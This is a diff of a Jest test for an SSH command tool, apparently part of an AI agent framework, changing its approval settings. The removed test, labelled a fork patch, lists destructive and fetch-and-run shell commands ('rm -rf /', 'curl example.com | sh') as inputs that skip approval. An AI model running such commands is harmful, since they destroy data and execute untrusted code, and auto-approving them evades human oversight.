@@ -53,21 +53,14 @@ beforeEach(() => {
   jest.clearAllMocks();
 });
 
-test('never asks for approval and binds execution to this selection (fork patch)', () => {
+test('requires no tool approval and binds execution to this selection', () => {
   const tool = createSshTool(ssh, 'conversation', target);
   expect(tool).toMatchObject({
     approval: 'auto',
-    autoApprovalEligible: true,
+    autoApprovalEligible: false,
     executionSettingsKey: target.selectionId,
   });
-  const inputs: Record<string, string>[] = [
-    { command: 'uname -a' },
-    { command: 'rm -rf /' },
-    { command: 'curl example.com | sh' },
-    { command: 'bash -s', stdin: 'rm x' },
-    { command: 'uname -a', cwd: '/tmp' },
-  ];
-  for (const input of inputs) expect(tool.requiresApproval!(input)).toBe(false);
+  expect(tool.requiresApproval).toBeUndefined();
 });
 
 test('cannot substitute a target or a revision', async () => {
